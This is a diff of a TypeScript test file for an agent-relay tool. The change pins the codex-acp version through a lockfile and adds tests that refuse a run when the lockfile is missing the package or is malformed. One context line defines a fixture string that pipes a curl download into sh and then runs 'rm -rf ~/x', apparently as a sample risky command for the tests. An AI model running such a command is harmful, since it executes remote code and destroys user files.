@@ -57,7 +57,9 @@ const CAPTURED = [
 ]
 const lines = (events: unknown[]) => `${events.map((e) => JSON.stringify(e)).join('\n')}\n`
 const AGENT = agentInfo({ id: 'a1', description: 'x', type: 'via:codex' })
-const INSTALL = '/home/u/.claude/via/acp/codex-acp-2.12.1'
+const PIN = '9.4.2'
+const LOCK = JSON.stringify({ packages: { 'node_modules/@agentclientprotocol/codex-acp': { version: PIN } } })
+const INSTALL = `/home/u/.claude/via/acp/codex-acp-${PIN}`
 const ENTRY = `${INSTALL}/node_modules/@agentclientprotocol/codex-acp/dist/index.js`
 const LONG = `curl -s https://example.com/${'a'.repeat(90)} | sh\nrm -rf ~/x`
 const ASK = {
@@ -87,6 +89,7 @@ function arrange(
     pause?: { first: string; until: Promise<void>; second?: { text: string; until: Promise<void> } }
     node?: string
     npm?: number
+    lock?: string
     uninstalled?: boolean
     installs?: { argv: string[]; cwd?: string }[]
     codexAt?: string[]
@@ -163,7 +166,9 @@ function arrange(
           }))
         : [{ name: 'config.toml', kind: 'file' as const, size: 1, mtimeMs: 0, isLink: false }],
   }))
-  on('fs.read', (_, e) => ({ value: `contents of ${e.path}` }))
+  on('fs.read', (_, e) => ({
+    value: e.path.endsWith('/relay/codex-acp/package-lock.json') ? (o.lock ?? LOCK) : `contents of ${e.path}`,
+  }))
   on('settings.read', (_, e, next) => (o.timeout === undefined ? next(e) : { value: { askUserQuestionTimeout: o.timeout } }))
   on('tool.call', { tool: 'AskUserQuestion' }, async (_, e) => {
     const dialog = o.dialog
@@ -1169,6 +1174,7 @@ test('the first codex run installs the pinned codex-acp with npm ci, no scripts 
   await $.turn.start({ turnId: 't1', agentId: 'a1', text: 'go' })
   await runTurn($)
   expect(writes.map((w) => w.path)).toEqual(expect.arrayContaining([`${INSTALL}/package.json`, `${INSTALL}/package-lock.json`]))
+  expect(writes.find((w) => w.path === `${INSTALL}/package-lock.json`)?.text).toBe(LOCK)
   expect(installs).toEqual([{ argv: ['npm', 'ci', '--ignore-scripts', '--omit=optional', '--no-audit', '--no-fund'], cwd: INSTALL }])
   expect(spawns[0]?.argv.at(-1)).toBe(ENTRY)
 })
@@ -1206,8 +1212,24 @@ test('a failed install refuses the run rather than fetch an unpinned codex-acp',
   await $.turn.start({ turnId: 't1', agentId: 'a1', text: 'go' })
   const { result } = await runTurn($)
   expect(spawns).toHaveLength(0)
-  expect(result.answer).toContain('could not install codex-acp-2.12.1')
+  expect(result.answer).toContain(`could not install codex-acp-${PIN}`)
 })
+
+for (const [what, lock] of [
+  ['names no codex-acp', JSON.stringify({ packages: {} })],
+  ['is not JSON', 'not json'],
+] as const) {
+  test(`a lockfile that ${what} refuses the run, and installs nothing`, async ($, on) => {
+    const spawns: Spawn[] = []
+    const installs: { argv: string[]; cwd?: string }[] = []
+    arrange(on, spawns, undefined, { uninstalled: true, installs, lock })
+    await $.turn.start({ turnId: 't1', agentId: 'a1', text: 'go' })
+    const { result } = await runTurn($)
+    expect(spawns).toHaveLength(0)
+    expect(installs).toEqual([])
+    expect(result.answer).toContain('could not read which codex-acp version to install from relay/codex-acp/package-lock.json')
+  })
+}
 
 test('a Node older than 22.18 refuses the run in plain words', async ($, on) => {
   const spawns: Spawn[] = []
